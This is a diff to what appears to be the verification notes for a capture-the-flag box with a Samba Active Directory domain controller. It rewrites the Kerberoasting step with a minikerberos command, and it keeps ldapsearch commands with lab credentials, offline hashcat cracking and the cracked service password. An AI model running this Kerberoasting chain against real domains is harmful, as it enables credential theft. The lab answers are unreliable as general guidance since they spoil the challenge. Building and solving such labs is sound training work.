@@ -3,11 +3,20 @@
 Verified for real on 2026-12-17: built the box image, provisioned a
 real per-team instance through a live `ctf-orchestrator`, and walked
 the complete 10-flag chain for real, including a genuine Kerberoasting
-attack against the box's real Samba AD DC (real AS-REQ/AS-REP via
-`kinit`, real TGS-REQ/TGS-REP via `kvno`, a real extracted
-`$krb5tgs$23$...` hash). No bugs found;
+attack against the box's real Samba AD DC and a real extracted
+`$krb5tgs$23$...` hash. No bugs found;
 `tests/test_phase21_domainzero_veteran_breachlog.py` (docker backend)
 passes cleanly, all 3 tests.
+
+Re-verified 2026-12-31: the Kerberoasting step's recommended tooling
+changed. Impacket (0.12.0 and 0.13.1) now fails every TGS-REQ against
+this box's Samba KDC with `KRB_AP_ERR_INAPP_CKSUM` -- confirmed by
+direct reproduction, including Impacket's own ccache-reuse path (`-k
+-no-pass` against a ccache from a real `kinit`+`kvno`), which this doc
+previously recommended as the workaround. `minikerberos`'s
+`minikerberos-kerberoast` CLI (a separate implementation) succeeds
+immediately -- see the updated command block below and
+[`README.md`](README.md) for the full explanation.
 
 ## Verified chain
 
@@ -24,12 +33,21 @@ LDAPTLS_REQCERT=never ldapsearch -x -H ldaps://<host>:<ldaps_port> \
     -D "CN=a.reyes,CN=Users,DC=domainzero,DC=local" -w 'Threat-Hunter-99!' \
     -b "DC=domainzero,DC=local" "(sAMAccountName=a.reyes)" description
 
-# The real Kerberoasting chain against the box's own KDC (port 88):
-echo "Threat-Hunter-99!" | kinit a.reyes@DOMAINZERO.LOCAL
-kvno HTTP/dc1.domainzero.local@DOMAINZERO.LOCAL
-# then extract the crackable hash from the ccache, e.g. with
-# impacket's describeTicket.py /tmp/krb5cc_0 (or GetUserSPNs.py style
-# tooling) -> a real $krb5tgs$23$... hash for svc-reports-sync
+# The real Kerberoasting chain against the box's own KDC (port 88).
+# Impacket (0.12.0 and 0.13.1) fails here with KRB_AP_ERR_INAPP_CKSUM
+# on every TGS-REQ it makes or authenticates with -- confirmed by
+# direct reproduction, re-checked 2026-12-31 -- regardless of whether
+# you use its own GetUserSPNs.py directly or feed it a ccache from a
+# real kinit+kvno via -k. minikerberos (a separate implementation)
+# works immediately; AES etypes must be forced since its default
+# etype list still includes the same broken RC4 path:
+pip install minikerberos
+minikerberos-kerberoast \
+    "kerberos+password://DOMAINZERO.LOCAL\a.reyes:Threat-Hunter-99!@<host>" \
+    DOMAINZERO.LOCAL svc-reports-sync -e 18
+# -> a real $krb5tgs$23$... hash for svc-reports-sync (still
+# RC4-encrypted -- that's the account's own stored key, independent of
+# the AES etype the request negotiated)
 # Crack it offline (hashcat -m 19700 / john) -> Autumn-Sync-2024!
 
 # Flag 5: the cracked password binds as svc-reports-sync over LDAPS
@@ -60,5 +78,5 @@ time -- confirming a live submission on the real platform accepts
 these. The Kerberoasting step itself is easiest run from a disposable
 container with `--network host` against the box's published KDC port
 (`docker run --rm --network host python:3.11-slim bash -c '...'`,
-installing `krb5-user` + `pip install impacket` inside it) rather than
-needing those tools pre-installed on your own machine.
+`pip install minikerberos` inside it) rather than needing it
+pre-installed on your own machine.
